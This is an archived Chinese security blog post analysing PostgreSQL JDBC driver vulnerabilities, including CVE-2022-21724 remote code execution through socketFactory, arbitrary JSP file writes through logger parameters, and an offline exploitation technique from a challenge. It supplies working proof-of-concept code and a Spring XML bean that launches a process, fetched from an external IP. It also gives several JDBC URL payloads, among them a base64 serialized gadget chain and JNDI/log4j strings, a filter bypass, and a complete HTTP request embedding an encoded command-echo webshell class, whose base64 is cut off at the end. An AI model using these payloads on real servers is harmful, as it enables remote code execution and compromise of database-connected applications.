@@ -1,0 +1,429 @@
+---
+title: PostgreSQL-JDBC-Attack
+author: curlysean
+blog_name: CurlySean's Blog
+blog_url: https://curlysean.github.io/
+source_url: https://curlysean.github.io/2025/08/07/PostgreSQL-JDBC-Attack
+published_at: '2025-08-07'
+archived_at: '2027-01-02'
+category: 01-web-security
+tags:
+- JDBC
+summary: 这里是 CurlySean 的个人技术博客，记录漏洞研究、代码审计与攻防实践，整理可以复现、验证与继续推演的技术细节。
+license: 版权归原作者所有
+content_hash: sha256:303682457c2f2b18b2047233a2b9fad2812a62e07b9d5bfc10db6bfab1598d36
+---
+
+> **原文标题**：PostgreSQL-JDBC-Attack
+> **作者 / 博客**：curlysean（[CurlySean's Blog](https://curlysean.github.io/)）
+> **原文链接**：<https://curlysean.github.io/2025/08/07/PostgreSQL-JDBC-Attack>
+> **发布日期**：2025-08-07 ｜ **归档日期**：2027-01-02
+> **版权声明**：本文归档仅用于网络安全技术学习与防原链接失效备份，版权归原作者所有。如原作者不希望被收录，请提交 Issue，我们将第一时间移除。
+
+---
+
+FIELD NOTE / 2025
+
+[Java ↗](/categories/Java/)
+
+ON THIS PAGE
+
+发布2025.08.07
+
+更新2025.08.07
+
+阅读**约 8 分钟**
+
+标签**1**
+
+## 前言
+
+之前学习过通过Mysql驱动进行JDBC反序列化，最近有听到JDBC不出网的利用方式，今天来学习一下
+
+## PostgreSQL-JDBC RCE
+
+### PostgreSQL Diver出网利用
+
+#### 影响版本
+
+受影响版本如下：
+
+- < 42.2.25
+- >= 42.3.0，< 42.3.2
+
+#### 漏洞环境
+
+首先在本地构造一个触发漏洞的环境，在pom.xml中导入PostgreSQL依赖
+
+```xml
+<!-- https://mvnrepository.com/artifact/org.postgresql/postgresql -->
+<dependency>
+    <groupId>org.postgresql</groupId>
+    <artifactId>postgresql</artifactId>
+    <version>42.3.0</version>
+<dependency>
+<dependency>
+    <groupId>org.springframework</groupId>
+    <artifactId>spring-context-support</artifactId>
+    <version>4.1.4.RELEASE</version>
+</dependency>
+```
+
+将以下内容写入poc.xml文件中，并通过`python -m http.server 80`开启一个http服务
+
+```xml
+<beans xmlns="http://www.springframework.org/schema/beans"
+       xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance"
+       xsi:schemaLocation="
+     http://www.springframework.org/schema/beans http://www.springframework.org/schema/beans/spring-beans.xsd">
+    <bean id="test" class="java.lang.ProcessBuilder">
+        <constructor-arg value="calc.exe" />
+        <property name="whatever" value="#{test.start()}"/>
+    </bean>
+</beans>
+```
+
+构造以下漏洞验证代码
+
+```java
+import java.sql.DriverManager;
+
+public class cve_2022_21724 {
+    public static void main(String[]args)throws Exception{
+        String socketFactoryClass = "org.springframework.context.support.ClassPathXmlApplicationContext";
+        String socketFactoryArg = "http://101.36.122.13/poc.png";
+        String dbUrl = "jdbc:postgresql://127.0.0.1:5432/?socketFactory="+socketFactoryClass+"&socketFactoryArg="+socketFactoryArg;
+        System.out.println(dbUrl);
+        DriverManager.getConnection(dbUrl);
+    }
+}
+```
+
+同时可以使用如下Poc，可以将文件置空
+
+```java
+jdbc:postgresql://127.0.0.1:5432/test/?socketFactory=java.io.FileOutputStream&socketFactoryArg=test.txt
+```
+
+#### 漏洞分析
+
+在`DiverManager.getConnection(dbUrl)`处打一个断点，跟入
+
+![PostgreSQL-JDBC-Attack](./images/01.webp)
+
+判断出使用`postgresql`的JDBC驱动进行连接
+
+![PostgreSQL-JDBC-Attack](./images/02.webp)
+
+parseURL会从url中将参数解析出来（里面的逻辑这里不看了，师傅们可以自己去看一下），并调用`makeConnection`开始连接数据库
+
+![PostgreSQL-JDBC-Attack](./images/03.webp)
+
+跟进`PgConnection`的构造方法中，这里调用`ConnectionFactory#openConnection`，将连接数据库所需要的参数传入
+
+![PostgreSQL-JDBC-Attack](./images/04.webp)
+
+跟进到`ConnectionFactoryImpl#openConnectionImpl`方法中，因为我们的可控都在info中，因此我们只需要跟着info走就行
+
+![PostgreSQL-JDBC-Attack](./images/05.webp)
+
+再次跟进到`SocketFactoryFactory.getSocketFactory(info)`方法中，这里get到了`socketFactoryClassName`和`socketFactoryArg`，并传入`instantiate`方法中
+
+![PostgreSQL-JDBC-Attack](./images/06.webp)
+
+在`ObjectFactory#instantiate`中，实际是通过反射调用去构造一个`ClassPathXmlApplicationContext`类
+
+![PostgreSQL-JDBC-Attack](./images/07.webp)
+
+跟到`ClassPathXmlApplicationContext`的构造函数中，首先将xml文件的远程url地址赋值`configLocations`，然后调用`refresh`方法，我们跟进查看
+
+![PostgreSQL-JDBC-Attack](./images/08.webp)
+
+这里的`obtainFreshBeanFactory`方法，是从远程加载我们的xml文件内容的，跟进看看
+
+![PostgreSQL-JDBC-Attack](./images/09.webp)
+
+跟入`refreshBeanFactory`，调用了`loadBeanDefinitions`方法，继续跟进查看
+
+![PostgreSQL-JDBC-Attack](./images/10.webp)
+
+最后在`reader#loadBeanDefinitions`中读取了我们的xml文件内容
+
+![PostgreSQL-JDBC-Attack](./images/11.webp)
+
+返回`refresh`方法中，漏洞的触发在`finishBeanFactoryInitialization`方法内，这里对我们传入的poc.xml文件进行解析，最后SPEL表达式的执行，然后触发漏洞
+
+![PostgreSQL-JDBC-Attack](./images/12.webp)
+
+漏洞触发情况如下
+
+![PostgreSQL-JDBC-Attack](https://cdn.nlark.com/yuque/0/2025/png/44744277/1752721424465-20e7cd1a-28f5-45cc-a1d3-900e0a1ed300.png?x-oss-process=image/format,webp)
+
+#### 其他利用方式
+
+其他的利用方式这里就不分析了，只给出相关Poc
+
+##### JLabel
+
+CS RCE 的套娃，需要依赖 batik-swing，同时对 JDK 环境及版本也有要求。
+
+```http
+jdbc:postgresql:///?socketFactory=javax.swing.JLabel&socketFactoryArg=<html><object classid="org.apache.batik.swing.JSVGCanvas"><param name="URI" value="http://localhost:8080/1.xml"></object></html>
+```
+
+##### MiniAdmin
+
+Mysql的套娃，需要有mysql-connector-java（这个类在高版本才有）
+
+```http
+jdbc:postgresql:///?socketFactory=com.mysql.cj.jdbc.admin.MiniAdmin&socketFactoryArg=jdbc:mysql://127.0.0.1:3306/test?...
+```
+
+##### IniEnvironment
+
+在 ActiveMQ 不出网利用中出现的类，可以配合 BCEL 加载以及反序列化，需要依赖 activemq-shiro 以及对应依赖
+
+```http
+jdbc:postgresql:///?socketFactory=org.apache.activemq.shiro.env.IniEnvironment&socketFactoryArg=%5Bmain%5D%0Abs%20%3D%20org.apache.activemq.util.ByteSequence%0Amessage%20%3D%20org.apache.activemq.command.ActiveMQObjectMessage%0Abs.data%20%3D%20rO0ABXNyABdqYXZhLnV0aWwuUHJpb3JpdHlRdWV1ZZTaMLT7P4KxAwACSQAEc2l6ZUwACmNvbXBhcmF0b3J0ABZMamF2YS91dGlsL0NvbXBhcmF0b3I7eHAAAAACc3IAK29yZy5hcGFjaGUuY29tbW9ucy5iZWFudXRpbHMuQmVhbkNvbXBhcmF0b3LjoYjqcyKkSAIAAkwACmNvbXBhcmF0b3JxAH4AAUwACHByb3BlcnR5dAASTGphdmEvbGFuZy9TdHJpbmc7eHBzcgA%2Fb3JnLmFwYWNoZS5jb21tb25zLmNvbGxlY3Rpb25zLmNvbXBhcmF0b3JzLkNvbXBhcmFibGVDb21wYXJhdG9y%2B%2FSZJbhusTcCAAB4cHQAEG91dHB1dFByb3BlcnRpZXN3BAAAAANzcgA6Y29tLnN1bi5vcmcuYXBhY2hlLnhhbGFuLmludGVybmFsLnhzbHRjLnRyYXguVGVtcGxhdGVzSW1wbAlXT8FurKszAwAGSQANX2luZGVudE51bWJlckkADl90cmFuc2xldEluZGV4WwAKX2J5dGVjb2Rlc3QAA1tbQlsABl9jbGFzc3QAEltMamF2YS9sYW5nL0NsYXNzO0wABV9uYW1lcQB%2BAARMABFfb3V0cHV0UHJvcGVydGllc3QAFkxqYXZhL3V0aWwvUHJvcGVydGllczt4cAAAAAAAAAAAdXIAA1tbQkv9GRVnZ9s3AgAAeHAAAAACdXIAAltCrPMX%2BAYIVOACAAB4cAAAAU3K%2Frq%2BAAAAMQAWAQA0b3JnL2FwYWNoZS93aWNrZXQvYmF0aWsvYnJpZGdlL1NWR0Jyb2tlbkxpbmtQcm92aWRlcgcAAQEAEGphdmEvbGFuZy9PYmplY3QHAAMBAAY8aW5pdD4BAAMoKVYBAARDb2RlDAAFAAYKAAQACAEAEWphdmEvbGFuZy9SdW50aW1lBwAKAQAKZ2V0UnVudGltZQEAFSgpTGphdmEvbGFuZy9SdW50aW1lOwwADAANCgALAA4BABZvcGVuIC1hIENhbGN1bGF0b3IuYXBwCAAQAQAEZXhlYwEAJyhMamF2YS9sYW5nL1N0cmluZzspTGphdmEvbGFuZy9Qcm9jZXNzOwwAEgATCgALABQAIQACAAQAAAAAAAEAAQAFAAYAAQAHAAAAGgACAAEAAAAOKrcACbgADxIRtgAVV7EAAAAAAAB1cQB%2BABAAAAEayv66vgAAADQAEQEANW9yZy9hcGFjaGUvY29tbW9ucy9qYW0vcHJvdmlkZXIvSmFtU2VydmljZUZhY3RvcnlJbXBsBwABAQAQamF2YS9sYW5nL09iamVjdAcAAwEAClNvdXJjZUZpbGUBABpKYW1TZXJ2aWNlRmFjdG9yeUltcGwuamF2YQEAEHNlcmlhbFZlcnNpb25VSUQBAAFKBXHmae48bUcYAQANQ29uc3RhbnRWYWx1ZQEABjxpbml0PgEAAygpVgwADAANCgAEAA4BAARDb2RlACEAAgAEAAAAAQAaAAcACAABAAsAAAACAAkAAQABAAwADQABABAAAAARAAEAAQAAAAUqtwAPsQAAAAAAAQAFAAAAAgAGcHQAAWFwdwEAeHEAfgANeA%3D%3D%0Abs.length%20%3D%201628%0Abs.offset%20%3D%200%0Amessage.content%20%3D%20%24bs%0Amessage.trustAllPackages%20%3D%20true%0Amessage.object.x%20%3D%20x
+```
+
+##### HikariConfig
+
+利用 Properties 方式，走 HikariConfig 触发 JNDI，需要依赖 HikariCP
+
+```http
+jdbc:postgresql:///?socketFactory=com.zaxxer.hikari.HikariConfi&metricRegistry=ldap://127.0.0.1:1389/exp
+```
+
+### 任意文件写入
+
+#### 影响版本
+
+该漏洞影响版本如下
+
+- 42.3.x < 42.3.3
+- 42.1.x
+
+#### 漏洞环境
+
+漏洞触发如下
+
+```java
+import java.sql.DriverManager;
+
+public class cve_2022_21724_filewrite {
+    public static void main(String[]args)throws Exception{
+        String loggerLevel="DEBUG";
+        String loggerFile="hack.jsp";
+        String shellContent="<%25test;%25>";
+
+        String dbUrl = "jdbc:postgresql:///?loggerLevel="+loggerLevel+"&loggerFile="+loggerFile+"&"+shellContent;
+        System.out.println(dbUrl);
+        DriverManager.getConnection(dbUrl);
+    }
+}
+```
+
+#### 漏洞分析
+
+看到`postgresql`驱动的`connect`方法中，在`makeConnection`方法前，有`setupLoggerFromProperties`方法，是用来配置Logger信息的
+
+![PostgreSQL-JDBC-Attack](./images/13.webp)
+
+跟到`setupLoggerFromProperties`中，首先判断LogLevel为DEBUG，然后获取到我们的文件名为`hack.jsp`（这里文件中并没有对filename进行过滤，我们这里可以通过`../`进行目录穿越，上传到任何地方）
+
+![PostgreSQL-JDBC-Attack](./images/14.webp)
+
+后面日志操作进行初始化，在文件夹下创建一个`hack.jsp`文件
+
+![PostgreSQL-JDBC-Attack](./images/15.webp)
+
+跳出`setupLoggerFromProperties`方法，下一步就进行了日志的记录，将我们的url记录到`hack.jsp`中，在java环境下，jsp文件中`<% %>`将被解析，也可以达到RCE的效果
+
+![PostgreSQL-JDBC-Attack](./images/16.webp)
+
+`hack.jsp`效果如下
+
+![PostgreSQL-JDBC-Attack](./images/17.webp)
+
+#### 其他利用方式
+
+##### log4j2
+
+在导入log4j版本为存在漏洞版本时，就可能配合log4j2实现JNDI注入
+
+```http
+jdbc:postgresql:///${jndi:ldap://127.0.0.1:1389/exp}?loggerLevel=TRACE&loggerFile=log.log
+```
+
+##### jar/war包等zip包
+
+此种利用方式就是生成一个纯 ASCII 范围内的 ZIP，并结合环境进行 Jar 包加载、War 包部署等姿势
+
+### 漏洞修复
+
+漏洞修复，是在各个接口实例化时，加上了期望类的判断
+
+![PostgreSQL-JDBC-Attack](./images/18.webp)
+
+## PostgreSQL不出网利用
+
+### 漏洞分析
+
+这里直接拿p神的挑战，来进行分析
+
+在我们到Controller之前，首先要经过一个Filter，要求我们的参数中不能同时包含`jdbc:postgresql`和`socketFactory`
+
+![PostgreSQL-JDBC-Attack](./images/19.webp)
+
+这里我们利用`getParameter`方法和在controller来get参数解析差异进行绕过，`getParameter`方法在有多个url参数时，只获取第一个url
+
+传入url如下
+
+可以看到在Filter中`request.getParameter(url)`方法中，接收到的只有`jdbc:postgresql://127.0.0.1:5432/test/?a=`，这里的url并不同时包含`jdbc:postgresql`和`socketFactory`，因此我们可以走到Controller中
+
+```
+?url=jdbc:postgresql://127.0.0.1:5432/test/?a=&url=%26socketFactory=org.springframework.context.support.ClassPathXmlApplicationContext%26socketFactoryArg=1
+```
+
+![PostgreSQL-JDBC-Attack](./images/20.webp)
+
+走到Controller中，我们可以看到，接受的参数为`jdbc:postgresql://127.0.0.1:5432/test/?a=,&socketFactory=org.springframework.context.support.ClassPathXmlApplicationContext&socketFactoryArg=1`
+
+![PostgreSQL-JDBC-Attack](./images/21.webp)
+
+这里通过一个`,`替换了`&url`，以逗号为分隔符，将两个url参数拼接到一起，这样就可以成功绕过Filter的阻碍
+
+我们继续看到Controller中，这里这段代码，直接禁止程序进行网络访问操作（之前不知道，现在才理解了为什么会有那么多不出网情况下的利用），因此我们无法通过http请求来获取Poc里面的值
+
+```java
+System.setSecurityManager(new ForbiddenNetworkAccessSecurityManager());
+```
+
+![PostgreSQL-JDBC-Attack](./images/22.webp)
+
+接下来就要解析Url里面的环境变量了
+
+我们使用`${catalina.home}`作为`socketFactoryArg`的值
+
+跟到`ClassPathXmlApplicationContext`的构造方法内，走入`setConfigLoacations`方法中，里面有个`resolvePath`，继续跟进
+
+![PostgreSQL-JDBC-Attack](./images/23.webp)
+
+跟进`resolvePath`后继续跟入`getEnvironment`方法内，这里的`createEnvronment`创建了一个`StandardEnvironment`对象，这个对象是spring中用来处理环境变量的类
+
+![PostgreSQL-JDBC-Attack](./images/24.webp)
+
+步出，准备跟进`resolveRequiredPlaceholders`方法
+
+![PostgreSQL-JDBC-Attack](./images/25.webp)
+
+继续跟进`doResolcePlaceholders`方法，应该是通过构造的`strictHelper`对text的内容进行解析
+
+![PostgreSQL-JDBC-Attack](./images/26.webp)
+
+一步一步跟到`parseStringValue`中，这里将`${}`中的内容截取出来
+
+![PostgreSQL-JDBC-Attack](./images/27.webp)
+
+然后将`catalina.home`的值解析成了我们tomcat临时文件的路径
+
+![PostgreSQL-JDBC-Attack](./images/28.webp)
+
+当我们以文件上传的格式传入数据时，就会创建这个临时文件，内容是我们所上传的东西，在调用完成后这个文件就会消失
+
+![PostgreSQL-JDBC-Attack](./images/29.webp)
+
+临时文件的名称是随机的，但是我们可以通过通配符来匹配临时文件从而进行命令执行，这里我们将`socketFactoryArg`的值替换为`file://${catalina.home}/**/*.tmp`进行分析
+
+在refresh方法中，进行加载文件时，会走到getResources方法中，调用栈如下
+
+```java
+getResources:279, PathMatchingResourcePatternResolver (org.springframework.core.io.support)
+getResources:1423, AbstractApplicationContext (org.springframework.context.support)
+loadBeanDefinitions:231, AbstractBeanDefinitionReader (org.springframework.beans.factory.support)
+loadBeanDefinitions:203, AbstractBeanDefinitionReader (org.springframework.beans.factory.support)
+loadBeanDefinitions:265, AbstractBeanDefinitionReader (org.springframework.beans.factory.support)
+loadBeanDefinitions:128, AbstractXmlApplicationContext (org.springframework.context.support)
+loadBeanDefinitions:94, AbstractXmlApplicationContext (org.springframework.context.support)
+refreshBeanFactory:130, AbstractRefreshableApplicationContext (org.springframework.context.support)
+obtainFreshBeanFactory:671, AbstractApplicationContext (org.springframework.context.support)
+refresh:553, AbstractApplicationContext (org.springframework.context.support)
+<init>:144, ClassPathXmlApplicationContext (org.springframework.context.support)
+<init>:85, ClassPathXmlApplicationContext (org.springframework.context.support)
+```
+
+经过一些判断后，最终会走到`isPattern`方法处
+
+![PostgreSQL-JDBC-Attack](./images/30.webp)
+
+我们跟进查看一下该方法，可看到该方法里面的代码逻辑是判断：路径字符中是否有用通配符，从而决定是否要做模式匹配搜索
+
+![PostgreSQL-JDBC-Attack](./images/31.webp)
+
+走入`findPathMatchingResources`方法中，跟进`doFindPathMatchingFileResources`
+
+![PostgreSQL-JDBC-Attack](./images/32.webp)
+
+`doFindPathMatchingFileResources`方法中，就可以找到我们的临时文件，最后通过file协议读取内容
+
+![PostgreSQL-JDBC-Attack](./images/33.webp)
+
+通过JavaChains构建一个回显马xml，然后构造数据包进行请求
+
+![PostgreSQL-JDBC-Attack](./images/34.webp)
+
+构造数据包如下，一个数据包就可以完成不出网的利用
+
+```http
+POST /jdbc?url=jdbc:postgresql:///test/?a=&url=%26socketFactory=org.springframework.context.support.ClassPathXmlApplicationContext%26socketFactoryArg=file://%24%7bcatalina.home%7d/**/*.tmp HTTP/1.1
+Host: 192.168.111.1:8080
+Accept-Language: zh-CN,zh;q=0.9,en;q=0.8,en-GB;q=0.7,en-US;q=0.6
+Upgrade-Insecure-Requests: 1
+User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/138.0.0.0 Safari/537.36 Edg/138.0.0.0
+Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.7
+Accept-Encoding: gzip, deflate
+X-Authorization: whoami
+Content-Type: multipart/form-data; boundary=----WebKitFormBoundaryIg9FMRJD9ScjO8dH
+Content-Length: 135
+
+------WebKitFormBoundaryIg9FMRJD9ScjO8dH
+Content-Disposition: form-data; name="1"
+
+<beans xmlns="http://www.springframework.org/schema/beans"
+       xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance"
+       xsi:schemaLocation="http://www.springframework.org/schema/beans
+                           http://www.springframework.org/schema/beans/spring-beans.xsd">
+    <bean id="decoder" class="org.springframework.beans.factory.config.MethodInvokingFactoryBean">
+        <property name="staticMethod" value="javax.xml.bind.DatatypeConverter.parseBase64Binary"/>
+        <property name="arguments">
+            <list>
+                <value>yv66vgAAADIBOwEAXm9yZy9hcGFjaGUvY29tbW9tcy9iZWFudXRpbHMvY295b3RlL2ludHJvc3BlY3QvQW5ub3RhdGVkTWVtYmVyMjA5ZjAxMzVmYzM5NDY2ZDg0ZWY3NWZlODA2YmZjYjgHAAEBABBqYXZhL2xhbmcvT2JqZWN0BwADAQAGPGluaXQ+AQADKClWAQATamF2YS9sYW5nL0V4Y2VwdGlvbgcABwwABQAGCgAEAAkBAANydW4MAAsABgoAAgAMAQAQZ2V0UmVxSGVhZGVyTmFtZQEAFCgpTGphdmEvbGFuZy9TdHJpbmc7AQAPWC1BdXRob3JpemF0aW9uCAAQAQAeamF2YS9sYW5nL05vU3VjaEZpZWxkRXhjZXB0aW9uBwASAQATamF2YS9sYW5nL1Rocm93YWJsZQcAFAEAEGphdmEvbGFuZy9UaHJlYWQHABYBAApnZXRUaHJlYWRzCAAYAQAPamF2YS9sYW5nL0NsYXNzBwAaAQASW0xqYXZhL2xhbmcvQ2xhc3M7BwAcAQARZ2V0RGVjbGFyZWRNZXRob2QBAEAoTGphdmEvbGFuZy9TdHJpbmc7W0xqYXZhL2xhbmcvQ2xhc3M7KUxqYXZhL2xhbmcvcmVmbGVjdC9NZXRob2Q7DAAeAB8KABsAIAEAGGphdmEvbGFuZy9yZWZsZWN0L01ldGhvZAcAIgEADXNldEFjY2Vzc2libGUBAAQoWilWDAAkACUKACMAJgEABmludm9rZQEAOShMamF2YS9sYW5nL09iamVjdDtbTGphdmEvbGFuZy9PYmplY3Q7KUxqYXZhL2xhbmcvT2JqZWN0OwwAKAApCgAjACoBABNbTGphdmEvbGFuZy9UaHJlYWQ7BwAsAQAHZ2V0TmFtZQwALgAPCgAXAC8BAARodHRwCAAxAQAQamF2YS9sYW5nL1N0cmluZwcAMwEACGNvbnRhaW5zAQAbKExqYXZhL2xhbmcvQ2hhclNlcXVlbmNlOylaDAA1ADYKADQANwEACEFjY2VwdG9yCAA5AQAIZ2V0Q2xhc3MBABMoKUxqYXZhL2xhbmcvQ2xhc3M7DAA7ADwKAAQAPQEABnRhcmdldAgAPwEAEGdldERlY2xhcmVkRmllbGQBAC0oTGphdmEvbGFuZy9TdHJpbmc7KUxqYXZhL2xhbmcvcmVmbGVjdC9GaWVsZDsMAEEAQgoAGwBDAQAXamF2YS9sYW5nL3JlZmxlY3QvRmllbGQHAEUKAEYAJgEAA2dldAEAJihMamF2YS9sYW5nL09iamVjdDspTGphdmEvbGFuZy9PYmplY3Q7DABIAEkKAEYASgEACGVuZHBvaW50CABMAQAGdGhpcyQwCABOAQAHaGFuZGxlcggAUAEADWdldFN1cGVyY2xhc3MMAFIAPAoAGwBTAQAGZ2xvYmFsCABVAQAOZ2V0Q2xhc3NMb2FkZXIBABkoKUxqYXZhL2xhbmcvQ2xhc3NMb2FkZXI7DABXAFgKABsAWQEAIm9yZy5hcGFjaGUuY295b3RlLlJlcXVlc3RHcm91cEluZm8IAFsBABVqYXZhL2xhbmcvQ2xhc3NMb2FkZXIHAF0BAAlsb2FkQ2xhc3MBACUoTGphdmEvbGFuZy9TdHJpbmc7KUxqYXZhL2xhbmcvQ2xhc3M7DABfAGAKAF4AYQoAGwAvAQAKcHJvY2Vzc29ycwgAZAEAE2phdmEvdXRpbC9BcnJheUxpc3QHAGYBAARzaXplAQADKClJDABoAGkKAGcAagEAFShJKUxqYXZhL2xhbmcvT2JqZWN0OwwASABsCgBnAG0BAANyZXEIAG8BAAdnZXROb3RlCABxAQARamF2YS9sYW5nL0ludGVnZXIHAHMBAARUWVBFAQARTGphdmEvbGFuZy9DbGFzczsMAHUAdgkAdAB3AQAHdmFsdWVPZgEAFihJKUxqYXZhL2xhbmcvSW50ZWdlcjsMAHkAegoAdAB7AQAJZ2V0SGVhZGVyCAB9AQAJZ2V0TWV0aG9kDAB/AB8KABsAgAwADgAPCgACAIIBAAtnZXRSZXNwb25zZQgAhAEACWdldFdyaXRlcggAhgEADmphdmEvaW8vV3JpdGVyBwCIAQAGaGFuZGxlAQAmKExqYXZhL2xhbmcvU3RyaW5nOylMamF2YS9sYW5nL1N0cmluZzsMAIoAiwoAAgCMAQAFd3JpdGUBABUoTGphdmEvbGFuZy9TdHJpbmc7KVYMAI4AjwoAiQCQAQAFZmx1c2gMAJIABgoAiQCTAQAFY2xvc2UMAJUABgoAiQCWAQAEZXhlYwEAB29zLm5hbWUIAJkBABBqYXZhL2xhbmcvU3lzdGVtBwCbAQALZ2V0UHJvcGVydHkMAJ0AiwoAnACeAQALdG9Mb3dlckNhc2UMAKAADwoANAChAQADd2luCACjAQAHL2Jpbi9zaAgApQEAAi1jCACnAQAHY21kLmV4ZQgAqQEAAi9jCACrAQARamF2YS9sYW5nL1J1bnRpbWUHAK0BAApnZXRSdW50aW1lAQAVKClMamF2YS9sYW5nL1J1bnRpbWU7DACvALAKAK4AsQEAKChbTGphdmEvbGFuZy9TdHJpbmc7KUxqYXZhL2xhbmcvUHJvY2VzczsMAJgAswoArgC0AQARamF2YS9sYW5nL1Byb2Nlc3MHALYBAA5nZXRJbnB1dFN0cmVhbQEAFygpTGphdmEvaW8vSW5wdXRTdHJlYW07DAC4ALkKALcAugEAEWphdmEvdXRpbC9TY2FubmVyBwC8AQAYKExqYXZhL2lvL0lucHV0U3RyZWFtOylWDAAFAL4KAL0AvwEAAlxhCADBAQAMdXNlRGVsaW1pdGVyAQAnKExqYXZhL2xhbmcvU3RyaW5nOylMamF2YS91dGlsL1NjYW5uZXI7DADDAMQKAL0AxQEAAAgAxwEAB2hhc05leHQBAAMoKVoMAMkAygoAvQDLAQAXamF2YS9sYW5nL1N0cmluZ0J1aWxkZXIHAM0KAM4ACQEABmFwcGVuZAEALShMamF2YS9sYW5nL1N0cmluZzspTGphdmEvbGFuZy9TdHJpbmdCdWlsZGVyOwwA0ADRCgDOANIBAARuZXh0DADUAA8KAL0A1QEACHRvU3RyaW5nDADXAA8KAM4A2AEACmdldE1lc3NhZ2UMANoADwoACADbAQATW0xqYXZhL2xhbmcvU3RyaW5nOwcA3QEAE2phdmEvaW8vSW5wdXRTdHJlYW0HAN8BAAZleUplWEEIAOEBAApzdGFydHNXaXRoAQAVKExqYXZhL2xhbmcvU3RyaW5nOylaDADjAOQKADQA5QEABmxlbmd0aAwA5wBpCgA0AOgBAAZjaGFyQXQBAAQoSSlDDADqAOsKADQA7AEAFShDKUxqYXZhL2xhbmcvU3RyaW5nOwwAeQDuCgA0AO8BAAhwYXJzZUludAEAFShMamF2YS9sYW5nL1N0cmluZzspSQwA8QDyCgB0APMBAAEuCAD1AQAHaW5kZXhPZgwA9wDyCgA0APgBAAlzdWJzdHJpbmcBABYoSUkpTGphdmEvbGFuZy9TdHJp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